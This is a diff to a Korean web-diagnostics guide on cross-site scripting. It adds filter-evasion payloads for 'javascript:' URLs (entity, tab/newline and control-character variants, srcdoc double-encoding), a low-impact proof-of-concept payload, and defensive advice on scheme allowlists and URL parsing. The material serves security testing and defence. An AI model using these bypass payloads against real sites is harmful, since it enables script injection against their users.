@@ -2,7 +2,7 @@
 sidebar_position: 19
 title: XSS
 description: 웹 진단 - Cross-Site Scripting (XSS) 컨텍스트 판단, 페이로드, 우회 노트
-keywords: [XSS, Cross-Site Scripting, Reflected, Stored, DOM-based, 입력값 검증, OWASP A05, 길이 제한, iframe, named access, JavaScript Injection]
+keywords: [XSS, Cross-Site Scripting, Reflected, Stored, DOM-based, 입력값 검증, OWASP A05, 길이 제한, iframe, named access, JavaScript Injection, javascript URI, HTML 엔티티, URL scheme 검증, srcdoc]
 draft: false
 toc_max_heading_level: 3
 ---
@@ -156,7 +156,16 @@ java&#115;cript:confirm(document.domain)
 data:text/html,<svg onload=confirm(document.domain)>
 ```
 
+입력값이 들어갈 수 있는 URL 속성은 `href` 하나가 아니다. 반영 지점을 찾을 때 아래를 같이 훑는다.
+
+```text
+a href, iframe src, form action, button formaction,
+object data, embed src, svg xlink:href, base href
+```
+
 문자열 저장만으로는 부족하다. 링크 클릭, 리다이렉트, `location.href` 할당처럼 실제 navigation sink인지 확인한다.
+
+`java&#x73;cript:` 같은 엔티티 변형이 왜 동작하는지, 같은 발상으로 보이는 `%73`은 왜 실패하는지는 아래 `심화 사례: javascript: 스킴과 HTML 엔티티 우회`에서 파서 레이어 기준으로 정리한다.
 
 ### 5. DOM-based XSS
 
@@ -257,6 +266,40 @@ fetch('/api/me', {credentials:'include'})
 
 관리자 화면에서 실행되거나 인증 API가 피해자 권한으로 호출되면 영향도가 올라간다.
 
+#### 운영 화면용 저위험 PoC
+
+실사용자가 보는 화면이나 저장형 지점에서는 팝업 대신 흔적만 남기는 쪽이 안전하다.
+
+```html
+javascript:void(window.__xss004=1,document.title=String.fromCharCode(88,83,83,45,80,79,67,45,48,48,52))
+```
+
+파라미터에 실어 보낼 때는 아래처럼 전송용 인코딩을 씌운다.
+
+```text
+javascript%3Avoid(window.__xss004%3D1%2Cdocument.title%3DString.fromCharCode(88%2C83%2C83%2C45%2C80%2C79%2C67%2C45%2C48%2C48%2C52))
+```
+
+실행되면 `document.title`이 `XSS-POC-004`로 바뀌고 `window.__xss004 === 1`이 된다. 각 요소의 설계 의도는 다음과 같다.
+
+| 요소 | 목적 |
+| :--- | :--- |
+| `void(...)` | `javascript:` URL은 평가값이 `undefined`가 아니면 그 값으로 문서를 교체한다. 운영 화면을 날리지 않기 위한 장치다. |
+| 콤마 연산자 | `;` 없이 두 동작을 한 표현식으로 묶는다. 세미콜론 필터도 같이 피한다. |
+| `window.__xss004` | 콘솔·자동화에서 실행 여부를 결정적으로 판정하는 플래그 |
+| `document.title` | 탭 제목이 바뀌므로 스크린샷 한 장으로 증적이 성립한다 |
+| `String.fromCharCode` | 따옴표 없이 문자열을 만든다. 속성 조기 종료, entity 치환, 키워드 블랙리스트를 동시에 회피 |
+
+상황에 따라 구분해서 쓴다.
+
+| 상황 | 쓰는 payload |
+| :--- | :--- |
+| 1차 탐지, 테스트 계정, 개발·스테이징 | `confirm(document.domain)` 계열 |
+| 실사용자가 보는 운영 화면 | `void(...)` + 전역 플래그 + `document.title` |
+| 저장형 지점 | 저위험 PoC로 확인한 뒤 해당 레코드 정리 또는 정리 요청 기록 |
+
+판정은 브라우저 콘솔에서 확인한다. 삽입 전 `window.__xss004`가 `undefined`인 것을 먼저 기록해 기준선을 남긴다.
+
 ---
 
 ## 우회 매트릭스
@@ -271,7 +314,10 @@ fetch('/api/me', {credentials:'include'})
 | 괄호 제거 | tagged template | `` confirm`xss` `` |
 | `alert` 차단 | 다른 실행 함수 | `confirm`, `prompt`, `print`, `top['alert'](1)` |
 | `onload` / `onerror` 차단 | 다른 이벤트 | `onfocus`, `ontoggle`, `onanimationstart`, SVG `onbegin` |
-| `javascript:` 차단 | 인코딩/대소문자 변형 | `JaVaScRiPt:`, `java&#x73;cript:` |
+| `javascript:` 차단 | 인코딩/대소문자 변형 | `JaVaScRiPt:`, `java&#x73;cript:`, `&#106avascript:` |
+| `:` 차단 | 명명 엔티티 | `javascript&colon;confirm(document.domain)` |
+| 스킴 이름 중간 검사 | Tab/LF/CR 삽입 (URL 파서가 제거) | `java&#9;script:`, `java&NewLine;script:` |
+| URL 앞부분 검사 | 선행 제어문자·공백 트림 | `&#1;javascript:`, `  javascript:` |
 | `<`, `>` entity 처리 | 다른 컨텍스트로 전환 | JS string, URL, DOM sink |
 | CSP inline 차단 | CSP 정책 검토 | nonce, allowlist, JSONP, `unsafe-inline` 여부 |
 
@@ -689,6 +735,121 @@ HTML 메모 기능에는 허용할 요소와 속성을 정한 검증된 정화 �
 
 ---
 
+## 심화 사례: javascript: 스킴과 HTML 엔티티 우회
+
+페이로드 노트 `4. URL / href / redirect 컨텍스트`에서 이어지는 심화 사례다. `java&#x73;cript:` 같은 변형이 왜 동작하는지, 같은 발상으로 보이는 `%73`은 왜 실패하는지를 파서 레이어 기준으로 분리한다. 진단에서 "엔티티로 치환되니 안전하다"는 판단을 그대로 적으면 안 되는 구간이기도 하다.
+
+### 1. 엔티티 치환으로 URL 속성을 막지 못하는 이유
+
+브라우저의 처리 순서가 원인이다.
+
+```text
+HTML 토크나이저 → 속성값의 문자 참조(엔티티) 디코딩 → 최종 속성 문자열 → URL 파서가 스킴 판정
+```
+
+엔티티 디코딩이 URL 해석보다 **먼저** 끝난다. `href="&#106;avascript:confirm(1)"`은 URL 파서에 도달할 때 이미 `javascript:confirm(1)`이다.
+
+### 2. 두 가지 상황을 구분한다
+
+**상황 A — 출력 인코딩만 하고 URL 검증은 없는 경우**
+
+`htmlspecialchars($url, ENT_QUOTES)`는 `&`, `<`, `>`, `"`, `'`를 치환한다. 그런데 `javascript:confirm(document.domain)`에는 이 다섯 글자가 하나도 없다.
+
+```text
+입력:  javascript:confirm(document.domain)
+출력:  javascript:confirm(document.domain)   ← 변화 없음
+```
+
+**출력 인코딩은 URL 속성 컨텍스트를 방어하지 못한다.** 엔티티 변형이 필요 없는 케이스이며 실무에서 가장 흔하다. HTML body 컨텍스트가 안전하게 처리되는 것을 보고 URL 속성까지 같이 판단하면 놓친다.
+
+**상황 B — `javascript:` 문자열을 블랙리스트하는 경우**
+
+필터는 원문 바이트열을 보고 브라우저는 디코딩한 값을 본다. 이 비대칭이 엔티티 변형의 근거다.
+
+단, 출력 단에서 `&` → `&amp;` 치환이 제대로 걸리면 `&amp;#106;`처럼 리터럴로 남아 변형 자체가 무력화된다. 엔티티 우회가 통하는 구간은 **앱이 저장·필터 전에 스스로 엔티티를 디코딩하거나, 필터 통과 후 원문을 그대로 출력하는 구조**다.
+
+### 3. 스킴 부분에 넣을 수 있는 변형
+
+| 형태 | 예시 | 비고 |
+| :--- | :--- | :--- |
+| 10진 엔티티 | `&#106;avascript:` | `j` = 106 |
+| 세미콜론 생략 | `&#106avascript:` | 숫자 참조는 `;` 없이도 디코딩된다 |
+| 0 패딩 | `&#0000000106;avascript:` | 자릿수 제한 없음 |
+| 16진 엔티티 | `&#x6A;avascript:`, `&#X6a;avascript:` | 대소문자 무관 |
+| 명명 엔티티 | `javascript&colon;confirm(1)` | `:`가 필터될 때 |
+| 대소문자 혼용 | `JaVaScRiPt:` | 스킴은 대소문자를 구분하지 않는다 |
+
+### 4. 공백·제어문자 삽입
+
+URL 파서는 Tab(`0x09`), LF(`0x0A`), CR(`0x0D`)을 URL 전체에서 **제거**하고, 앞뒤의 C0 제어문자와 스페이스를 **트림**한다. 스킴 이름 중간을 끊어 정규식 필터를 피할 수 있다.
+
+```html
+<a href="java&#9;script:confirm(document.domain)">
+<a href="java&#x0A;script:confirm(document.domain)">
+<a href="java&NewLine;script:confirm(document.domain)">
+<a href="&#1;javascript:confirm(document.domain)">
+```
+
+스페이스는 제거 대상이 아니라 중간 삽입이 불가능하다. `java script:`, `javascript :` 는 둘 다 실패한다. 선행 공백은 트림되므로 `  javascript:` 는 동작한다.
+
+### 5. 엔티티는 되는데 퍼센트 인코딩은 안 되는 이유
+
+```html
+<a href="&#x6a;avascript:confirm(1)">   <!-- 동작 -->
+<a href="%6aavascript:confirm(1)">      <!-- 실패 -->
+```
+
+엔티티 디코딩은 **HTML 파서**가 URL 파서보다 먼저 수행한다. 반면 퍼센트 디코딩은 **URL 파서가 스킴을 확정한 뒤**에만 일어나고, 스킴 이름 자체는 디코딩 대상이 아니다. `%6a...`는 스킴 없는 상대경로로 처리된다.
+
+쿼리스트링에 붙는 `%3A`는 레이어가 다르므로 혼동하지 않는다.
+
+```text
+① 전송          ?url=javascript%3Aconfirm(1)
+② 파라미터 파싱  → "javascript:confirm(1)"
+③ HTML 반영      <a href="javascript:confirm(1)">
+④ URL 파서 스킴 판정 → 동작
+```
+
+`%3A`는 ②에서 풀리므로 유효하다. HTML에 직접 쓴 `%6a`는 ②가 없어서 실패한다. 즉 퍼센트 인코딩은 **전송 계층용**이고, 스킴 자체를 숨기려면 엔티티를 써야 한다.
+
+### 6. 적용 지점과 srcdoc 이중 디코딩
+
+브라우저별 편차가 크므로 대상 환경에서 직접 검증하고 결과를 기록한다.
+
+```html
+<a href="javascript:confirm(document.domain)">
+<iframe src="javascript:confirm(document.domain)">
+<form action="javascript:confirm(document.domain)"><input type=submit>
+<button formaction="javascript:confirm(document.domain)">
+<object data="javascript:confirm(document.domain)">
+<embed src="javascript:confirm(document.domain)">
+<svg><a xlink:href="javascript:confirm(document.domain)"><text x=20 y=20>click</text></a></svg>
+<base href="javascript:">
+```
+
+`<img src="javascript:...">`는 현대 브라우저에서 동작하지 않는다. 주소창 직접 입력은 스킴이 제거되고, `window.open('javascript:...')`도 대부분 차단된다. `<base href="javascript:">`는 문서의 상대 링크 전체에 영향을 주므로 운영 화면에서는 쓰지 않는다.
+
+`srcdoc`은 ① 속성값으로 한 번 엔티티 디코딩되고 ② 그 결과가 HTML로 다시 파싱된다. 안쪽 엔티티는 두 번 인코딩해야 살아남는다.
+
+```html
+<iframe srcdoc="&lt;a href=&quot;&amp;#106;avascript:confirm(1)&quot;&gt;click&lt;/a&gt;">
+```
+
+다만 `srcdoc` 안에서는 `&lt;svg onload=...&gt;`만으로 바로 실행되므로, 실제 진단에서 `javascript:`까지 갈 일은 많지 않다.
+
+### 7. 방어를 어느 지점에 적용할까
+
+1. 차단 목록이 아니라 **스킴 화이트리스트**로 판정한다. `http`, `https`, `mailto` 외에는 거부한다.
+2. 검증은 **디코딩 후**에 한다. 엔티티·공백·제어문자를 정규화하고 소문자로 맞춘 다음 스킴을 본다. 원문 대상 `indexOf("javascript:")`는 3장과 4장의 변형에 모두 뚫린다.
+3. 가능하면 **상대 URL만 허용**한다. `/`나 영숫자로 시작하지 않으면 거부하는 쪽이 실전에서 가장 견고하다.
+4. 자체 정규식 대신 **표준 URL 파서**로 판정한다. `new URL(value, base).protocol`을 기준으로 삼는다.
+5. CSP의 `script-src`는 `javascript:` URL도 통제한다. `'unsafe-inline'`이 없으면 차단되므로 2차 방어선으로 쓰되, 출력 검증의 대체 수단으로 보지 않는다. 정책 확인은 `security-headers.md`와 같이 본다.
+6. 프레임워크 기본 동작을 확인한다. React는 `href`의 `javascript:`를 차단하고, Angular는 `DomSanitizer`가 `unsafe:` 접두사로 변환한다. **Vue의 `v-bind:href`는 자동 정제가 없으므로 직접 검증해야 한다.**
+
+외부 URL 이동 자체가 쟁점인 경우는 [Open Redirect 문서](./open-redirect.md)와 같이 읽는다.
+
+---
+
 ## 참고자료
 
 ### 공식 및 테스트 가이드
@@ -697,6 +858,8 @@ HTML 메모 기능에는 허용할 요소와 속성을 정한 검증된 정화 �
 - [OWASP XSS Filter Evasion Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/XSS_Filter_Evasion_Cheat_Sheet.html)
 - [PortSwigger - Cross-site scripting](https://portswigger.net/web-security/cross-site-scripting)
 - [PortSwigger - XSS Cheat Sheet](https://portswigger.net/web-security/cross-site-scripting/cheat-sheet)
+- [WHATWG URL Standard - URL parsing](https://url.spec.whatwg.org/#url-parsing)
+- [WHATWG HTML - Named character references](https://html.spec.whatwg.org/multipage/named-characters.html)
 
 ### 커뮤니티 참고 / 도구
 
